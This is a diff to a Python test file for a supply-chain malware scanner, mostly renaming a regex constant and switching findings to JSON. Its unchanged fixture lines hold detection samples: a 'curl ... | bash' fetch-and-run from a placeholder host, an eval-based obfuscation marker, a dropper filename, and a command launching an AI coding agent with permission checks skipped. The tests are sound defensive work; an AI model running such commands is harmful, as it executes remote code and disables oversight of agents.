@@ -17,7 +17,7 @@ from stayawake.bots.security.signatures import every_signature, load_signatures
 from stayawake.bots.security.targets.base import ScanOptions, Target
 from tests.bots.security._osv_fixtures import mal_record, osv_zip
 from tests.support import samples
-from tests.support.matcher_findings import written
+from tests.support.matcher_findings import written_as_json
 from tests.support.rust_probe import ProbeCase
 
 MAL = {"id": "malicious-installed-package", "category": "supply-chain-dep", "severity": "critical",
@@ -35,19 +35,16 @@ MARKER = samples.joined("String.", samples.FROM_CHAR_CODE, "(127); ", "ev", "al(
 REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
 DROPPER = samples.joined("node setup_", "bun.js")
 AGENT = samples.joined("npx claude --dangerously-", "skip-permissions -p 'x'")
-_LONE_SURROGATE = re.compile("[\ud800-\udfff]")
+LONE_SURROGATE = re.compile("[\ud800-\udfff]")
 
 
 def _code_points(text: str) -> list:
     return [ord(character) for character in text]
 
 
-def _exact(finding: dict) -> dict:
-    """Write a finding's path as the probe answers it: its code points when it holds a lone surrogate. Takes the
-    finding. Returns it."""
-    if _LONE_SURROGATE.search(finding["path"]):
-        finding["path"] = {"code_points": _code_points(finding["path"])}
-    return finding
+def read_findings(main: dict) -> list:
+    """Read main's findings in one answer back from their JSON text. Takes the answer. Returns them."""
+    return [json.loads(finding["json"]) for finding in main["findings"]]
 
 
 def write_file(path: Path, data) -> Path:
@@ -121,7 +118,7 @@ class InstalledPackageAuditCase(ProbeCase):
         options.deep = deep
         target = Target(root, "probe", options, within=within)
         target.reads_checkout = reads_checkout
-        files = [rel for rel in target.iter_files() if not _LONE_SURROGATE.search(rel)]
+        files = [rel for rel in target.iter_files() if not LONE_SURROGATE.search(rel)]
         snapshot = {"files": files, "texts": {rel: target.read_text(rel) for rel in files},
                     "bytes": {rel: {"32000000": (lambda raw: None if raw is None else raw.hex())(target.read_bytes(rel, limit=32_000_000))}
                               for rel in files}}
@@ -155,16 +152,16 @@ class InstalledPackageAuditCase(ProbeCase):
         if isinstance(found, Exception):
             self.expected.append({"error": str(found)})
         else:
-            self.expected.append({"findings": [_exact(finding) for finding in written(found)],
+            self.expected.append({"findings": written_as_json(found),
                                   "notes": target.coverage_notes[notes_before:]})
         self.names.append(name)
         self.requests.append({"kind": "installed-package-audit", "root": str(root), "scan_root": str(target.scan_root),
                               "exclude_dirs": sorted(options.exclude_dirs), "options": {"deep": deep}, "database": str(self.database),
                               "home": str(home), "served": json.dumps(served), "every": json.dumps(every) if every else None,
                               "deep_sweep_budget": budget, "reads_checkout": reads_checkout, "exec_sink": exec_sink,
-                              "windows": {rel: read for rel, read in windows.items() if not _LONE_SURROGATE.search(rel)},
+                              "windows": {rel: read for rel, read in windows.items() if not LONE_SURROGATE.search(rel)},
                               "windows_by_code_points": [[_code_points(rel), read] for rel, read in windows.items()
-                                                         if _LONE_SURROGATE.search(rel)], **snapshot})
+                                                         if LONE_SURROGATE.search(rel)], **snapshot})
 
     def assert_probe_matches(self) -> None:
         answers = self.probe(self.requests)
